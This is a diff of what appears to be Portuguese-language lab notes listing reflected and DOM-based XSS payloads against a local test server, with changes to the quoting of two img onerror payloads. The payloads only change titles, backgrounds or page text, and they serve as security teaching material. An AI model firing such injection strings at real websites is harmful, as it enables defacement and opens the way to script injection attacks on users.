@@ -30,10 +30,10 @@ Com popup (alert), caso o navegador não esteja bloqueando:
 
 http://127.0.0.1:5000/busca?termo=<script>document.title='XSS+refletido'</script>
 http://127.0.0.1:5000/busca?termo=<script>document.body.style.background='lime'</script>
-http://127.0.0.1:5000/busca?termo=<img src=x onerror=document.title='via+img'>
+http://127.0.0.1:5000/busca?termo=<img src=x onerror="document.title='via_img'">
 
 ###XSS baseado em DOM:
 
 http://127.0.0.1:5000/saudacao#<svg onload=document.body.style.background='red'>
 http://127.0.0.1:5000/saudacao#<svg onload=document.title='XSS+DOM+funcionou'>
-http://127.0.0.1:5000/saudacao#<img src=x onerror=document.body.innerHTML='<h2>Invadido via DOM</h2>'>
+http://127.0.0.1:5000/saudacao#<img src=x onerror="document.body.innerHTML='Invadido via DOM'">
